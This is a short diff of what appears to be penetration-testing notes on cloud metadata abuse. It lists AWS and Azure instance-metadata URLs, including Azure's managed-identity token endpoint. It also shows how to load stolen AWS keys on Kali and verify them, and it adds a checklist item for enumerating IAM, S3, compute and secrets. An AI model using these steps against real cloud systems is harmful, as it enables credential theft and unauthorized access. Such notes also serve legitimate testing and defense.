@@ -35,6 +35,7 @@ http://169.254.169.254/latest/dynamic/instance-identity/document
 Keys found, on Kali:
 export AWS_ACCESS_KEY_ID='THE-KEY-ID' AWS_SECRET_ACCESS_KEY='THE-SECRET' AWS_SESSION_TOKEN='THE-TOKEN'
 aws sts get-caller-identity
+- [ ] The identity, IAM policy, S3, compute and secret enumeration that follows: :Pb aws
 Azure, with the header Metadata: true:
 http://169.254.169.254/metadata/instance?api-version=2021-02-01
 http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/
